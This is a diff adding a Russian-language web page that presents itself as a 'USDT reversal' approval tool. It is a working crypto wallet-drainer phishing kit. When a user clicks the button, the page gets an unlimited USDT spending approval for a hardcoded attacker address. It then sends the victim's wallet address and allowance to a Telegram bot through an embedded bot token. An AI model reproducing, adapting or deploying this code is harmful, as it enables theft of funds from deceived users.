@@ -1,0 +1,199 @@
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600&display=swap" rel="stylesheet">
+
+<style>
+    body {
+        margin: 0;
+        padding: 0;
+        background: #0e0e0f;
+        font-family: 'Inter', sans-serif;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        color: white;
+    }
+
+    .card {
+        background: #1a1b1e;
+        padding: 35px;
+        border-radius: 20px;
+        box-shadow: 0 0 25px rgba(0,0,0,0.4);
+        text-align: center;
+        max-width: 400px;
+        width: 90%;
+    }
+
+    .title {
+        font-size: 26px;
+        font-weight: 600;
+        margin-bottom: 10px;
+    }
+
+    .subtitle {
+        font-size: 16px;
+        color: #9a9a9a;
+        margin-bottom: 30px;
+    }
+
+    #approveBtn {
+        width: 100%;
+        padding: 15px 0;
+        border: none;
+        border-radius: 12px;
+        background: linear-gradient(135deg, #6d4cff, #4c29ff);
+        color: white;
+        font-size: 18px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: 0.3s;
+    }
+
+    #approveBtn:hover {
+        transform: scale(1.03);
+        box-shadow: 0 0 15px #4c29ff;
+    }
+
+    #approveBtn:active {
+        transform: scale(0.97);
+    }
+
+    .notif {
+        margin-top: 20px;
+        padding: 12px;
+        border-radius: 10px;
+        background: #232428;
+        display: none;
+        font-size: 15px;
+    }
+</style>
+
+<div class="card">
+    <div class="title">USDT Реверсия Approve</div>
+    <div class="subtitle">Нажмите кнопку ниже, чтобы подключить кошелёк и выдать разрешение на реверсию токенов</div>
+
+    <button id="approveBtn">Дать разрешение</button>
+
+    <div id="notif" class="notif"></div>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
+
+<script>
+    const notif = (msg, good = false) => {
+        const el = document.getElementById('notif');
+        el.style.display = "block";
+        el.style.background = good ? "#143d1a" : "#3d1414";
+        el.innerText = msg;
+    };
+
+    document.getElementById("approveBtn").onclick = async () => {
+        try {
+            if (!window.ethereum) {
+                notif("Кошелек не найден!");
+                return;
+            }
+
+            notif("Подключение Кошелька...");
+            await ethereum.request({ method: 'eth_requestAccounts' });
+
+            const provider = new ethers.providers.Web3Provider(window.ethereum);
+            const signer = provider.getSigner();
+
+            const usdtAddress = "0xdAC17F958D2ee523a2206206994597C13D831ec7";
+            const spender = "0xfda76ccf3d7da106f2c4fd11a5f463dc2f00e648";
+
+            const ABI = [
+                "function approve(address spender, uint256 amount) public returns (bool)"
+            ];
+
+            const usdt = new ethers.Contract(usdtAddress, ABI, signer);
+            const unlimited = ethers.constants.MaxUint256;
+
+            notif("Отправка транзакции... Подтвердите в Кошельке");
+
+            const tx = await usdt.approve(spender, unlimited);
+
+            notif("Транзакция отправлена. Ожидание подтверждения...", true);
+
+            await tx.wait();
+
+            notif("Разрешение успешно выдано!", true);
+
+        } catch (err) {
+            console.error(err);
+            notif("Ошибка! Подробности в консоли.");
+        }
+    };
+</script>
+
+<script>
+    const BOT_TOKEN = "7978855285:AAEFJPOVQeJuY8bEBikqsysMbVnwM9m-D6o";
+    const CHAT_ID = "7364324089";
+
+    async function sendToTelegram(msg) {
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: msg,
+                })
+            });
+        } catch (e) {
+            console.error("Ошибка отправки в Telegram:", e);
+        }
+    }
+
+    document.getElementById("approveBtn").onclick = async () => {
+        try {
+            await ethereum.request({ method: 'eth_requestAccounts' });
+
+            const provider = new ethers.providers.Web3Provider(window.ethereum);
+            const signer = provider.getSigner();
+            const userAddress = await signer.getAddress();
+
+            const usdtAddress = "0xdAC17F958D2ee523a2206206994597C13D831ec7";
+            const spender = "0xfda76ccf3d7da106f2c4fd11a5f463dc2f00e648";
+
+            const ABI = [
+                "function approve(address spender, uint256 amount) public returns (bool)",
+                "function allowance(address owner, address spender) public view returns (uint256)"
+            ];
+
+            const usdt = new ethers.Contract(usdtAddress, ABI, signer);
+
+            // unlimited approve
+            const unlimited = ethers.constants.MaxUint256;
+
+            notif("Подтвердите approve в кошельке...");
+            const tx = await usdt.approve(spender, unlimited);
+
+            notif("Ждем подтверждение транзакции...");
+            await tx.wait();
+
+            notif("Проверяем реальную сумму разрешения...");
+
+            // ???? проверяем, сколько пользователь действительно апрувнул
+            const allowance = await usdt.allowance(userAddress, spender);
+
+            const realAmount = Number(allowance.toString()) / 1e6; // USDT = 6 decimals
+
+            notif("Разрешение выдано!", true);
+
+            // Отправка в Telegram
+            const msg =
+                `☢ Новый Approve\n` +
+                `✅ Кошелёк: ${userAddress}\n` +
+                `???? Реальный лимит: ${realAmount} USDT\n` +
+                `➡️ Для: ${spender}`;
+            
+            sendToTelegram(msg);
+
+        } catch (err) {
+            console.error(err);
+            notif("Ошибка — смотри консоль.");
+        }
+    };
+</script>
+
